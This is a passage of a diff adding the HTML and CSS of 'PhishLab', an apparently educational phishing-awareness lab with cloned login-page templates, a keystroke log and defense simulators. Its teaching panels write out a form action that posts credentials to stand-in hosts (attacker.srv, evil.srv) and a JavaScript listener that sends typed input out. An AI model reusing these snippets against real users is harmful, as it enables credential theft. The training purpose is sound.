+    border-radius: 10px;
+    font-size: 0.7rem;
+    font-weight: 700;
+    font-family: var(--font-mono);
+    padding: 0 5px;
+  }
+
+  /* ============================================================
+     MODALS
+  ============================================================ */
+  .modal-overlay {
+    position: fixed; inset: 0;
+    background: rgba(0,0,0,0.8);
+    z-index: 1000;
+    display: flex; align-items: center; justify-content: center;
+    padding: 20px;
+    animation: fadeIn 0.2s ease;
+  }
+  .modal-overlay.hidden { display: none; }
+  .modal-box {
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    border-radius: var(--radius-lg);
+    max-width: 560px;
+    width: 100%;
+    max-height: 90vh;
+    overflow-y: auto;
+    animation: slideUp 0.3s ease;
+    box-shadow: 0 20px 60px rgba(0,0,0,0.8);
+  }
+  .modal-header {
+    padding: 16px 20px;
+    border-bottom: 1px solid var(--border);
+    display: flex; align-items: center; justify-content: space-between;
+  }
+  .modal-title { font-size: 1rem; font-weight: 600; color: var(--text-primary); }
+  .modal-close {
+    width: 30px; height: 30px;
+    background: none; border: 1px solid var(--border);
+    border-radius: var(--radius);
+    color: var(--text-muted);
+    cursor: pointer;
+    display: flex; align-items: center; justify-content: center;
+    transition: var(--transition);
+    font-size: 0.9rem;
+  }
+  .modal-close:hover { border-color: var(--accent-red); color: var(--accent-red); }
+  .modal-body { padding: 20px; }
+  .report-box {
+    background: var(--bg-input);
+    border: 1px solid var(--border);
+    border-radius: var(--radius);
+    padding: 14px;
+    font-family: var(--font-mono);
+    font-size: 0.78rem;
+    color: var(--text-secondary);
+    line-height: 1.8;
+    white-space: pre-wrap;
+    margin-bottom: 14px;
+  }
+  .report-box .rep-label { color: var(--text-muted); }
+  .report-box .rep-value { color: var(--text-primary); }
+  .report-box .rep-good { color: var(--accent-green); }
+  .report-actions { display: flex; gap: 8px; flex-wrap: wrap; }
+
+  /* 2FA MODAL */
+  .twofa-box { text-align: center; }
+  .twofa-icon { font-size: 2.5rem; margin-bottom: 12px; }
+  .twofa-title { font-size: 1.1rem; font-weight: 600; margin-bottom: 8px; color: var(--text-primary); }
+  .twofa-sub { font-size: 0.85rem; color: var(--text-secondary); margin-bottom: 20px; line-height: 1.5; }
+  .twofa-input-row { display: flex; gap: 8px; margin-bottom: 14px; justify-content: center; }
+  .twofa-input-row input {
+    width: 42px; height: 52px;
+    text-align: center;
+    font-size: 1.4rem;
+    font-weight: 700;
+    border: 2px solid var(--border);
+    border-radius: var(--radius);
+    background: var(--bg-input);
+    color: var(--text-primary);
+    font-family: var(--font-mono);
+    outline: none;
+    transition: var(--transition);
+  }
+  .twofa-input-row input:focus { border-color: var(--accent-blue); }
+  .twofa-edu { background: rgba(0,255,157,0.08); border: 1px solid rgba(0,255,157,0.2); border-radius: var(--radius); padding: 10px 12px; font-size: 0.78rem; color: var(--accent-green); font-family: var(--font-mono); line-height: 1.5; }
+
+  /* ============================================================
+     FOOTER
+  ============================================================ */
+  .app-footer {
+    background: var(--bg-card2);
+    border-top: 1px solid var(--border);
+    padding: 14px 20px;
+    font-size: 0.78rem;
+    color: var(--text-muted);
+    font-family: var(--font-mono);
+    line-height: 1.7;
+  }
+  .footer-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+    gap: 12px;
+    max-width: 1200px;
+    margin: 0 auto;
+  }
+  .footer-item { display: flex; align-items: flex-start; gap: 8px; }
+  .footer-item i { color: var(--accent-blue); flex-shrink: 0; margin-top: 2px; }
+
+  /* ============================================================
+     ANIMATIONS
+  ============================================================ */
+  @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+  @keyframes slideUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+  @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.4; } }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  @keyframes typeIn { from { width: 0; } to { width: 100%; } }
+
+  /* Loading spinner */
+  .spinner {
+    width: 40px; height: 40px;
+    border: 3px solid var(--border);
+    border-top-color: var(--accent-red);
+    border-radius: 50%;
+    animation: spin 0.8s linear infinite;
+    margin: 20px auto;
+  }
+
+  /* Info badge */
+  .info-badge {
+    display: inline-flex; align-items: center; gap: 4px;
+    background: rgba(58,134,255,0.1);
+    border: 1px solid rgba(58,134,255,0.25);
+    color: var(--accent-blue);
+    font-size: 0.72rem;
+    padding: 2px 8px;
+    border-radius: 20px;
+    font-family: var(--font-mono);
+  }
+  .warn-badge {
+    display: inline-flex; align-items: center; gap: 4px;
+    background: rgba(255,179,71,0.1);
+    border: 1px solid rgba(255,179,71,0.25);
+    color: var(--accent-orange);
+    font-size: 0.72px;
+    padding: 2px 8px;
+    border-radius: 20px;
+    font-family: var(--font-mono);
+    font-size: 0.72rem;
+  }
+
+  /* Focus styles */
+  *:focus-visible { outline: 2px solid var(--accent-blue); outline-offset: 2px; }
+
+  /* Notification toast */
+  .toast {
+    position: fixed;
+    bottom: 80px;
+    right: 20px;
+    background: var(--bg-card);
+    border: 1px solid var(--accent-green);
+    border-radius: var(--radius);
+    padding: 10px 16px;
+    font-size: 0.82rem;
+    color: var(--accent-green);
+    font-family: var(--font-mono);
+    z-index: 9999;
+    box-shadow: var(--neon-green);
+    animation: slideUp 0.3s ease;
+    max-width: 300px;
+  }
+
+  /* Divider */
+  .h-divider { border: none; border-top: 1px solid var(--border); margin: 8px 0; }
+
+  /* Small info text */
+  .edu-note {
+    font-size: 0.73rem;
+    color: var(--text-muted);
+    font-family: var(--font-mono);
+    line-height: 1.6;
+    padding: 6px 8px;
+    background: rgba(0,0,0,0.2);
+    border-radius: var(--radius);
+    margin-top: 6px;
+  }
+  [data-theme="light"] .edu-note { background: rgba(0,0,0,0.04); }
+
+  /* Scrollable overflow for mobile */
+  @media (max-width: 767px) {
+    .keystroke-log { overflow-x: auto; }
+    .creds-table-wrap { overflow-x: auto; }
+    .col-clone, .col-edu, .col-logs {
+      max-height: none;
+      overflow-y: visible;
+    }
+    .app-body { overflow: visible; }
+    .clone-select { min-width: unset; }
+  }
+</style>
+</head>
+<body>
+
+<!-- ============================================================
+     BLOCKED SCREEN
+============================================================ -->
+<div id="blocked-screen" class="hidden">
+  <div class="blocked-box">
+    <i class="fa-solid fa-shield-halved"></i>
+    <h2>Access Restricted</h2>
+    <p>PhishLab only runs in isolated local environments for security reasons. This prevents accidental exposure or misuse.</p>
+    <p><strong>To use PhishLab, open the file locally:</strong></p>
+    <code>file:///path/to/index.html</code><br>
+    <code>http://localhost:8080</code><br>
+    <code>http://127.0.0.1:5500</code>
+    <p style="margin-top:16px; font-size:0.8rem; color: var(--text-muted);">Or run: <code style="display:inline; padding:3px 8px;">python -m http.server 8080</code></p>
+  </div>
+</div>
+
+<!-- ============================================================
+     CONSENT SCREEN
+============================================================ -->
+<div id="consent-screen">
+  <div class="consent-box">
+    <div class="consent-logo">
+      <div class="logo-text">🧪 PhishLab</div>
+      <div class="logo-sub">Credential Harvesting Demo · Educational Only</div>
+    </div>
+    <div class="consent-warning">
+      ⚠️ THIS IS A SECURITY EDUCATION TOOL ⚠️<br>
+      Simulated attacks for awareness training only
+    </div>
+    <div class="consent-items">
+      <div class="consent-item"><i class="fa-solid fa-flask"></i><span>This lab simulates phishing attacks in a completely isolated browser environment. No data is transmitted externally.</span></div>
+      <div class="consent-item"><i class="fa-solid fa-lock"></i><span>All "captured" credentials are stored in sessionStorage only and deleted when you close this tab.</span></div>
+      <div class="consent-item"><i class="fa-solid fa-graduation-cap"></i><span>The goal is to understand how credential harvesting works so you can defend against it.</span></div>
+    </div>
+    <div class="consent-checkboxes">
+      <label class="consent-check">
+        <input type="checkbox" id="cb1" aria-label="Understand lab environment">
+        <span>I understand this is a lab environment and will <strong>only enter fake/demo credentials</strong> (e.g., demo@example.com)</span>
+      </label>
+      <label class="consent-check">
+        <input type="checkbox" id="cb2" aria-label="Understand ethical use">
+        <span>I will <strong>not use these techniques</strong> against real websites or users. I understand unauthorized phishing is illegal.</span>
+      </label>
+      <label class="consent-check">
+        <input type="checkbox" id="cb3" aria-label="Understand educational purpose">
+        <span>I am using this tool for <strong>security education, CTF, or awareness training</strong> purposes only.</span>
+      </label>
+    </div>
+    <button id="enter-lab-btn" disabled aria-label="Enter PhishLab">
+      <i class="fa-solid fa-flask"></i> Enter PhishLab
+    </button>
+    <div style="margin-top:12px; text-align:center;">
+      <div class="spinner" id="consent-spinner" style="display:none;"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ============================================================
+     MAIN APP
+============================================================ -->
+<div id="main-app">
+
+  <!-- HEADER -->
+  <header class="app-header">
+    <div class="header-logo">
+      <div class="logo-icon">🧪</div>
+      <div>
+        <div class="logo-name"><span>Phish</span>Lab</div>
+      </div>
+      <div class="logo-badge">EDU · v2.0</div>
+    </div>
+    <div class="header-controls">
+      <div class="session-badge">
+        <span class="dot"></span>
+        <span>SESSION ONLY · NO DATA LEAVES</span>
+      </div>
+      <button class="theme-toggle" id="theme-toggle" aria-label="Toggle theme" title="Toggle dark/light theme">
+        <i class="fa-solid fa-moon" id="theme-icon"></i>
+      </button>
+    </div>
+  </header>
+
+  <!-- THREE COLUMN BODY -->
+  <div class="app-body">
+
+    <!-- ══════════════════════════════════════════
+         COLUMN 1: CLONE PAGE
+    ══════════════════════════════════════════ -->
+    <div class="col-clone">
+      <div class="section-header">
+        <span class="section-title red"><i class="fa-solid fa-clone"></i> Phishing Page Clone</span>
+        <span class="info-badge"><i class="fa-solid fa-eye"></i> Victim View</span>
+      </div>
+
+      <!-- Controls -->
+      <div class="clone-controls">
+        <select class="clone-select" id="template-select" aria-label="Select phishing template">
+          <option value="google">🔵 Google – Sign In</option>
+          <option value="facebook">🔷 Facebook – Log In</option>
+          <option value="microsoft">🟦 Microsoft – Sign In</option>
+          <option value="github">⚫ GitHub – Sign In</option>
+        </select>
+        <button class="btn btn-blue" id="diff-btn" aria-label="Toggle diff viewer">
+          <i class="fa-solid fa-code-compare"></i> Show Diff
+        </button>
+      </div>
+
+      <!-- Diff Viewer -->
+      <div class="diff-viewer" id="diff-viewer">
+        <div style="padding:8px 14px 4px; font-size:0.72rem; font-weight:600; color:var(--accent-orange); font-family:var(--font-mono); letter-spacing:1px;">
+          ⚡ DIFFERENCES FROM REAL SITE
+        </div>
+        <div class="diff-row bad">
+          <span class="diff-icon"><i class="fa-solid fa-globe"></i></span>
+          <div>
+            <div class="diff-label">URL Mismatch</div>
+            <div class="diff-value">Real: <span class="real" id="diff-real-url">accounts.google.com</span> → Fake: <span class="fake" id="diff-fake-url">g00gle.com</span></div>
+          </div>
+        </div>
+        <div class="diff-row bad">
+          <span class="diff-icon"><i class="fa-solid fa-lock-open"></i></span>
+          <div>
+            <div class="diff-label">SSL Certificate</div>
+            <div class="diff-value">Real: <span class="real">Trusted CA (DigiCert)</span> → Fake: <span class="fake">Self-signed / Let's Encrypt (unverified)</span></div>
+          </div>
+        </div>
+        <div class="diff-row bad">
+          <span class="diff-icon"><i class="fa-solid fa-code"></i></span>
+          <div>
+            <div class="diff-label">Form Action</div>
+            <div class="diff-value">Real: <span class="real">POST /login</span> → Fake: <span class="fake" id="diff-fake-action">POST http://attacker.srv/collect</span></div>
+          </div>
+        </div>
+        <div class="diff-row warn">
+          <span class="diff-icon"><i class="fa-solid fa-shield-halved"></i></span>
+          <div>
+            <div class="diff-label">Security Headers</div>
+            <div class="diff-value">Missing: <span class="fake">CSP, X-Frame-Options, HSTS</span></div>
+          </div>
+        </div>
+        <div class="diff-row warn">
+          <span class="diff-icon"><i class="fa-solid fa-key"></i></span>
+          <div>
+            <div class="diff-label">Password Manager</div>
+            <div class="diff-value">Won't autofill on <span class="fake" id="diff-fake-url2">g00gle.com</span> – <span class="real">domain mismatch detected</span></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Watermark banner -->
+      <div class="watermark-banner" aria-label="Lab watermark">
+        🧪 LAB DEMO – DO NOT ENTER REAL CREDENTIALS 🧪
+      </div>
+
+      <!-- Clone page area -->
+      <div class="clone-page-wrapper">
+        <div class="demo-watermark-bg" aria-hidden="true" id="watermark-bg"></div>
+        <div class="clone-page-content" id="clone-page-content">
+          <!-- Injected by JS -->
+        </div>
+      </div>
+
+      <!-- Validation messages -->
+      <div style="padding: 0 16px 8px;">
+        <div class="field-error" id="field-error"><i class="fa-solid fa-triangle-exclamation"></i> Please fill in all fields before submitting.</div>
+        <div class="real-pw-warning" id="real-pw-warning">⚠️ LAB USE ONLY – This looks like a real password. Never enter real credentials in phishing labs.</div>
+      </div>
+    </div>
+
+    <!-- ══════════════════════════════════════════
+         COLUMN 2: EDUCATIONAL PANEL
+    ══════════════════════════════════════════ -->
+    <div class="col-edu">
+      <div class="section-header">
+        <span class="section-title green"><i class="fa-solid fa-graduation-cap"></i> Educational Panel</span>
+        <span class="info-badge"><i class="fa-solid fa-shield"></i> Defense</span>
+      </div>
+
+      <!-- DOMAIN INTELLIGENCE -->
+      <div class="edu-section">
+        <div class="section-header" style="position:relative; top:0;">
+          <span class="section-title orange"><i class="fa-solid fa-magnifying-glass-chart"></i> Domain Intelligence</span>
+        </div>
+        <div class="domain-panel">
+          <div class="domain-select-wrap">
+            <select class="clone-select" id="domain-select" aria-label="Select domain for intelligence">
+              <option value="google">g00gle.com (Google lookalike)</option>
+              <option value="facebook">faceb00k.com (Facebook lookalike)</option>
+              <option value="microsoft">micros0ft.com (Microsoft lookalike)</option>
+              <option value="github">githubb.com (GitHub lookalike)</option>
+            </select>
+          </div>
+          <div class="domain-intel-box">
+            <div class="domain-intel-header">⚡ DOMAIN INTELLIGENCE – <span id="di-domain">g00gle.com</span></div>
+            <div class="domain-intel-row">
+              <span class="icon">⏱️</span>
+              <div>Domain Age: <span id="di-age" class="domain-age-badge">2 hours (NEW)</span></div>
+            </div>
+            <div class="domain-intel-row">
+              <span class="icon">🔒</span>
+              <div>SSL: <span id="di-ssl" style="color:var(--accent-orange)">Self-signed (not trusted)</span></div>
+            </div>
+            <div class="domain-intel-row">
+              <span class="icon">🕵️</span>
+              <div>WHOIS: <span id="di-whois" style="color:var(--accent-orange)">Privacy protection (owner hidden)</span></div>
+            </div>
+            <div class="domain-intel-row">
+              <span class="icon">🌍</span>
+              <div>Registrar: <span id="di-registrar" style="color:var(--text-secondary)">NameCheap (bulk registrar)</span></div>
+            </div>
+            <div class="domain-intel-row">
+              <span class="icon">🚨</span>
+              <div>Risk Score: <span class="domain-risk">99/100 – PHISHING LIKELY</span></div>
+            </div>
+          </div>
+          <div class="edu-note" style="margin-top:8px;">💡 Attackers register lookalike domains hours before campaigns. Always check domain age, SSL issuer, and WHOIS data before logging in.</div>
+        </div>
+      </div>
+
+      <!-- ATTACK TIMELINE -->
+      <div class="edu-section">
+        <div class="section-header" style="position:relative;top:0;">
+          <span class="section-title orange"><i class="fa-solid fa-bolt"></i> Attack Timeline</span>
+          <button class="btn btn-orange" id="simulate-btn" aria-label="Simulate attack timeline">
+            <i class="fa-solid fa-play"></i> Simulate
+          </button>
+        </div>
+        <div class="timeline-panel">
+          <div class="timeline-box">
+            <div class="timeline-header">
+              <span>⚡ ATTACK SIMULATION TIMELINE ⚡</span>
+              <span id="timeline-total" style="color:var(--text-muted);">TOTAL: 3.5 min</span>
+            </div>
+            <div class="ts-progress"><div class="ts-progress-fill" id="ts-progress-fill"></div></div>
+            <div id="timeline-steps">
+              <!-- Steps injected by JS -->
+            </div>
+          </div>
+          <div class="edu-note" style="margin-top:8px;">💡 Attackers can clone and deploy a convincing phishing page in under 5 minutes using off-the-shelf tools like HTTrack, GoPhish, or Evilginx.</div>
+          <div style="margin-top:8px; display:flex; gap:6px;">
+            <button class="btn btn-orange" id="simulate-btn2" style="flex:1; justify-content:center;" aria-label="Run attack simulation">
+              <i class="fa-solid fa-play"></i> Run Simulation
+            </button>
+            <button class="btn" id="reset-timeline-btn" style="justify-content:center;" aria-label="Reset timeline">
+              <i class="fa-solid fa-rotate-left"></i> Reset
+            </button>
+            <button class="btn btn-green" id="toggle-defense-btn" style="flex:1; justify-content:center;" aria-label="Toggle defense counter">
+              <i class="fa-solid fa-shield"></i> Defenses
+            </button>
+          </div>
+        </div>
+      </div>
+
+      <!-- HOW IT WORKS ACCORDION -->
+      <div class="edu-section">
+        <div class="section-header" style="position:relative;top:0;">
+          <span class="section-title blue"><i class="fa-solid fa-book-open"></i> How Phishing Works</span>
+        </div>
+
+        <!-- Accordion 1 -->
+        <div class="accordion-header" onclick="toggleAccordion(this)" aria-expanded="false">
+          <span><i class="fa-solid fa-clone" style="color:var(--accent-red);margin-right:8px;"></i>1. How attackers clone pages</span>
+          <i class="fa-solid fa-chevron-down acc-icon" style="color:var(--text-muted);"></i>
+        </div>
+        <div class="accordion-body">
+          <div class="edu-step">
+            <div class="edu-step-num">1</div>
+            <div>Target a popular login page (Google, Office365, etc.) used by victims</div>
+          </div>
+          <div class="edu-step">
+            <div class="edu-step-num">2</div>
+            <div>Use "Save As..." or tools like <strong>HTTrack</strong>, <strong>wget</strong>, or browser DevTools to copy HTML/CSS/JS</div>
+          </div>
+          <div class="edu-step">
+            <div class="edu-step-num">3</div>
+            <div>Host on a VPS or bulletproof hosting under a lookalike domain</div>
+          </div>
+          <div class="edu-step">
+            <div class="edu-step-num">4</div>
+            <div>Send phishing emails directing victims to the fake page</div>
+          </div>
+        </div>
+
+        <!-- Accordion 2 -->
+        <div class="accordion-header" onclick="toggleAccordion(this)" aria-expanded="false">
+          <span><i class="fa-solid fa-code" style="color:var(--accent-orange);margin-right:8px;"></i>2. How form actions are modified</span>
+          <i class="fa-solid fa-chevron-down acc-icon" style="color:var(--text-muted);"></i>
+        </div>
+        <div class="accordion-body">
+          <div style="margin-bottom:8px; font-size:0.82rem;">Original legitimate form:</div>
+          <div class="code-block">&lt;form action="/login" method="POST"&gt;</div>
+          <div style="margin:8px 0; font-size:0.82rem;">Modified by attacker:</div>
+          <div class="code-block"><span class="code-bad">&lt;form action="http://evil.srv/capture" method="POST"&gt;</span></div>
+          <div style="font-size:0.82rem; color:var(--text-secondary); line-height:1.6;">When victim submits, credentials go to attacker's server. Modern phishing kits also forward to real site so victim doesn't notice.</div>
+        </div>
+
+        <!-- Accordion 3 -->
+        <div class="accordion-header" onclick="toggleAccordion(this)" aria-expanded="false">
+          <span><i class="fa-solid fa-key" style="color:var(--accent-purple);margin-right:8px;"></i>3. How credentials are intercepted</span>
+          <i class="fa-solid fa-chevron-down acc-icon" style="color:var(--text-muted);"></i>
+        </div>
+        <div class="accordion-body">
+          <div class="code-block">// Attacker's JavaScript listener
+document.querySelector('#email').addEventListener('input', e =&gt; {
+  fetch('/log', { method:'POST', 
+    body: JSON.stringify({field:'email', val: e.target.value})
+  });
+});</div>
+          <div style="font-size:0.82rem; color:var(--text-secondary); margin-top:8px; line-height:1.6;">Advanced kits like <strong>Evilginx</strong> use reverse proxy to capture real session cookies, bypassing 2FA entirely.</div>
+        </div>
+
+        <!-- Accordion 4 -->
+        <div class="accordion-header" onclick="toggleAccordion(this)" aria-expanded="false">
+          <span><i class="fa-solid fa-shield-halved" style="color:var(--accent-green);margin-right:8px;"></i>4. Detection tips & defense</span>
+          <i class="fa-solid fa-chevron-down acc-icon" style="color:var(--text-muted);"></i>
+        </div>
+        <div class="accordion-body">
+          <div class="checklist-item good"><i class="fa-solid fa-check-circle"></i><span>Always check the URL bar – look for lookalike characters (0 vs o, rn vs m)</span></div>
+          <div class="checklist-item good"><i class="fa-solid fa-check-circle"></i><span>Use a password manager – it won't autofill on wrong domains</span></div>
+          <div class="checklist-item good"><i class="fa-solid fa-check-circle"></i><span>Enable phishing-resistant 2FA (FIDO2/WebAuthn hardware keys)</span></div>
+          <div class="checklist-item good"><i class="fa-solid fa-check-circle"></i><span>Check domain age and SSL certificate issuer before logging in</span></div>
+          <div class="checklist-item good"><i class="fa-solid fa-check-circle"></i><span>Report suspicious emails to security@yourcompany.com</span></div>
+          <div class="checklist-item bad"><i class="fa-solid fa-times-circle"></i><span>Don't trust visual appearance – phishing pages look identical to real ones</span></div>
+          <div class="checklist-item bad"><i class="fa-solid fa-times-circle"></i><span>Don't trust HTTPS/padlock alone – attackers use free SSL certificates too</span></div>
+        </div>
+      </div>
+
+      <!-- DEFENSE TOGGLES -->
+      <div class="edu-section">
+        <div class="section-header" style="position:relative;top:0;">
+          <span class="section-title green"><i class="fa-solid fa-shield"></i> Defense Simulator</span>
+        </div>
+        <div class="defense-panel">
+          <!-- Toggle 1: Password Manager -->
+          <div class="defense-toggle-row">
+            <div class="defense-label">
+              <strong><i class="fa-solid fa-key" style="color:var(--accent-blue);margin-right:6px;"></i>Password Manager</strong>
+              Won't autofill on lookalike domains. Autocomplete disabled.
+            </div>
+            <label class="toggle-switch" aria-label="Toggle password manager simulation">
+              <input type="checkbox" id="toggle-pwmgr" onchange="applyDefenses()">
+              <span class="toggle-slider"></span>
+            </label>
+          </div>
+          <!-- Toggle 2: 2FA -->
+          <div class="defense-toggle-row">
+            <div class="defense-label">
+              <strong><i class="fa-solid fa-mobile-screen" style="color:var(--accent-orange);margin-right:6px;"></i>2FA Simulator</strong>
+              After login, shows 2FA challenge. Even stolen passwords need 2nd factor.
+            </div>
+            <label class="toggle-switch" aria-label="Toggle 2FA simulation">
+              <input type="checkbox" id="toggle-2fa" onchange="applyDefenses()">
+              <span class="toggle-slider"></span>
+            </label>
+          </div>
+          <!-- Toggle 3: WebAuthn -->
+          <div class="defense-toggle-row">
+            <div class="defense-label">
+              <strong><i class="fa-solid fa-usb" style="color:var(--accent-purple);margin-right:6px;"></i>WebAuthn / Hardware Key</strong>
+              Hardware keys use origin-binding – impossible to phish.
+            </div>
+            <label class="toggle-switch" aria-label="Toggle WebAuthn simulation">
+              <input type="checkbox" id="toggle-webauthn" onchange="applyDefenses(); toggleWebauthnCard()">
+              <span class="toggle-slider"></span>
+            </label>
+          </div>
+
+          <!-- WebAuthn Card -->
+          <div id="webauthn-card" class="webauthn-card" style="padding:10px 0; display:none;">
+            <div style="font-size:0.8rem; color:var(--text-secondary); margin-bottom:8px;">🔑 Hardware key origin binding check:</div>
+            <div class="webauthn-compare">
+              <div class="webauthn-item safe">
+                <div class="wa-domain">accounts.google.com</div>
+                <div class="wa-status">✅</div>
+                <div style="font-size:0.7rem; color:var(--accent-green);">ALLOWED<br>Domain matches</div>
+              </div>
+              <div class="webauthn-item danger">
+                <div class="wa-domain" id="wa-fake-domain">g00gle.com</div>
+                <div class="wa-status">❌</div>
+                <div style="font-size:0.7rem; color:var(--accent-red);">BLOCKED<br>Domain mismatch</div>
+              </div>
+            </div>
+            <div class="edu-note" style="margin-top:8px;">FIDO2/WebAuthn keys cryptographically bind to the origin URL. Even a perfect visual clone is blocked.</div>
+          </div>
+        </div>
+      </div>
+
+    </div><!-- /col-edu -->
+
+    <!-- ══════════════════════════════════════════
+         COLUMN 3: LOGS & REPORTS
+    ══════════════════════════════════════════ -->
+    <div class="col-logs">
+      <div class="section-header">
+        <span class="section-title red"><i class="fa-solid fa-terminal"></i> Attacker Logs</span>
+        <span class="warn-badge"><i class="fa-solid fa-eye"></i> Attacker View</span>
+      </div>
+
+      <!-- KEYSTROKE LOG -->
+      <div class="keystroke-panel">
+        <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:8px;">
+          <div style="font-size:0.75rem; font-weight:600; color:var(--text-muted); font-family:var(--font-mono); letter-spacing:1px; text-transform:uppercase;">
+            <i class="fa-solid fa-keyboard" style="color:var(--accent-orange);"></i> Keystroke Log (Real-time)
+          </div>
+          <div id="ks-paused-badge" style="display:none;" class="warn-badge">⏸ PAUSED</div>
+        </div>
+        <div class="keystroke-log" id="keystroke-log" role="log" aria-live="polite" aria-label="Keystroke capture log">
+          <div class="ks-entry" style="color:var(--text-muted); font-style:italic;">// Waiting for keystrokes...</div>
+        </div>
+        <div class="ks-controls">
+          <button class="btn btn-orange" id="pause-ks-btn" onclick="toggleKsPause()" aria-label="Pause keystroke log">
+            <i class="fa-solid fa-pause"></i> Pause
+          </button>
+          <button class="btn btn-red" onclick="clearKsLog()" aria-label="Clear keystroke log">
+            <i class="fa-solid fa-trash"></i> Clear
+          </button>
+        </div>
+        <div class="ks-edu-text">
+          <i class="fa-solid fa-circle-info" style="color:var(--accent-blue);"></i>
+          Attackers capture every keystroke using JavaScript <code>input</code> event listeners. This runs silently in the background – the victim never knows.
+        </div>
+      </div>
+
+      <hr class="h-divider">
+
+      <!-- CAPTURED CREDENTIALS -->
+      <div class="creds-panel">
+        <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:8px;">
+          <div style="font-size:0.75rem; font-weight:600; color:var(--text-muted); font-family:var(--font-mono); letter-spacing:1px; text-transform:uppercase;">
+            <i class="fa-solid fa-database" style="color:var(--accent-red);"></i> Captured Credentials
+          </div>
+          <span class="creds-count" id="creds-count">0</span>
+        </div>
+        <div class="creds-table-wrap">
+          <table class="creds-table" id="creds-table">
+            <thead>
+              <tr>
+                <th>Time</th>
+                <th>Template</th>
+                <th>Email/User</th>
+                <th>Pass</th>
+                <th>Actions</th>
+              </tr>
+            </thead>
+            <tbody id="creds-tbody">
+              <tr><td colspan="5"><div class="creds-empty"><i class="fa-solid fa-inbox"></i><br>No credentials captured yet.<br>Try submitting a form above.</div></td></tr>
+            </tbody>
+          </table>
+        </div>
+        <div class="creds-actions">
+          <button class="btn btn-red" onclick="clearCredsConfirm()" aria-label="Clear all credentials">
+            <i class="fa-solid fa-trash"></i> Clear All
+          </button>
+          <button class="btn btn-green" onclick="exportJSON()" aria-label="Export credentials as JSON">
+            <i class="fa-solid fa-download"></i> Export JSON
+          </button>
+          <button class="btn btn-orange" onclick="reportAll()" aria-label="Report all phishing attempts">
+            <i class="fa-solid fa-flag"></i> Report All
+          </button>
+        </div>
+        <div class="edu-note" style="margin-top:8px;">
+          <i class="fa-solid fa-lock" style="color:var(--accent-green);"></i> All data stored in sessionStorage only. Cleared on tab close. Never sent externally.
+        </div>
+      </div>
+
+    </div><!-- /col-logs -->
+  </div><!-- /app-body -->
+
+  <!-- FOOTER -->
+  <footer class="app-footer">
+    <div class="footer-grid">
+      <div class="footer-item"><i class="fa-solid fa-lock"></i><span>Educational purpose only. Never use against real sites or users without explicit authorization.</span></div>
+      <div class="footer-item"><i class="fa-solid fa-book"></i><span>Part of security awareness training. Understanding threats is the first step to defending against them.</span></div>
+      <div class="footer-item"><i class="fa-solid fa-triangle-exclamation"></i><span>Real attackers won't show these warnings. Always verify URLs and SSL certificates before logging in.</span></div>
+      <div class="footer-item"><i class="fa-solid fa-flask"></i><span>This lab runs entirely in your browser. No data leaves this tab. Open Network tab to verify.</span></div>
+    </div>
+  </footer>
+
+</div><!-- /main-app -->
+
+<!-- ============================================================
+     MODALS
+============================================================ -->
+
+<!-- Report Modal -->
+<div class="modal-overlay hidden" id="report-modal" role="dialog" aria-modal="true" aria-label="Phishing report">
+  <div class="modal-box">
+    <div class="modal-header">
+      <div class="modal-title">📧 Simulated Phishing Report</div>
+      <button class="modal-close" onclick="closeModal('report-modal')" aria-label="Close modal"><i class="fa-solid fa-xmark"></i></button>
+    </div>
+    <div class="modal-body">
+      <div style="margin-bottom:10px; font-size:0.82rem; color:var(--text-secondary);">
+        This simulates what a real phishing report to a security team would contain:
+      </div>
+      <div class="report-box" id="report-content"></div>
+      <div class="report-actions">
+        <button class="btn btn-blue" onclick="copyReport()" aria-label="Copy report to clipboard">
+          <i class="fa-solid fa-copy"></i> Copy Report
+        </button>
+        <button class="btn btn-green" onclick="simulateFTC()" aria-label="Simulate reporting to FTC">
+          <i class="fa-solid fa-paper-plane"></i> Forward to FTC (Simulated)
+        </button>
+        <button class="modal-close btn" onclick="closeModal('report-modal')" style="width:auto; padding:8px 14px;">
+          Close
+        </button>
+      </div>
+      <div class="edu-note" style="margin-top:12px;">
+        <i class="fa-solid fa-circle-info" style="color:var(--accent-blue);"></i>
+        Average domain takedown time: <strong>4-6 hours</strong>. Faster reporting = fewer victims. Report real phishing to: <strong>reportphishing@apwg.org</strong> and <strong>phishing-report@us-cert.gov</strong>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- 2FA Modal -->
+<div class="modal-overlay hidden" id="twofa-modal" role="dialog" aria-modal="true" aria-label="Two factor authentication">
+  <div class="modal-box" style="max-width:380px;">
+    <div class="modal-header">
+      <div class="modal-title">🔐 2FA Required</div>
+      <button class="modal-close" onclick="closeModal('twofa-modal')" aria-label="Close 2FA modal"><i class="fa-solid fa-xmark"></i></button>
+    </div>
+    <div class="modal-body">
+      <div class="twofa-box">
+        <div class="twofa-icon">📱</div>
+        <div class="twofa-title">Two-Factor Authentication</div>
+        <div class="twofa-sub" id="twofa-sub">Enter the 6-digit code from your authenticator app.<br><small style="color:var(--accent-orange);">Note: Evilginx-style attacks can relay this in real-time.</small></div>
+        <div class="twofa-input-row" id="twofa-inputs">
+          <input type="text" maxlength="1" pattern="[0-9]" aria-label="2FA digit 1">
+          <input type="text" maxlength="1" pattern="[0-9]" aria-label="2FA digit 2">
+          <input type="text" maxlength="1" pattern="[0-9]" aria-label="2FA digit 3">
+          <input type="text" maxlength="1" pattern="[0-9]" aria-label="2FA digit 4">
+          <input type="text" maxlength="1" pattern="[0-9]" aria-label="2FA digit 5">
+          <input type="text" maxlength="1" pattern="[0-9]" aria-label="2FA digit 6">
+        </div>
+        <button class="btn btn-blue" style="width:100%; justify-content:center; padding:10px;" onclick="submit2FA()">
+          <i class="fa-solid fa-lock"></i> Submit Code
+        </button>
+        <div class="twofa-edu" style="margin-top:14px;">
